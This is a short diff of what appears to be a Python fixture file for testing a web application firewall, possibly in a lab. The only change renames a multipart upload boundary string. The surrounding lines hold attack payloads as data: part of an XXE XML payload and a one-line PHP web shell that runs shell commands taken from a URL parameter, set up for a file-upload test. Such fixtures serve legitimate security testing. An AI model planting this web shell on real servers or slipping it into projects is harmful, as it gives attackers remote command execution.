@@ -18,7 +18,7 @@ XXE_XML = (
     '<data>&xxe;</data>'
 )
 
-UPLOAD_BOUNDARY = "----MinnowTpwafLabBoundary"
+UPLOAD_BOUNDARY = "----ArremonTpwafLabBoundary"
 UPLOAD_SHELL = b"<?php system($_GET['cmd']); ?>\n"
 UPLOAD_BODY = (
     ("--" + UPLOAD_BOUNDARY + "\r\n"
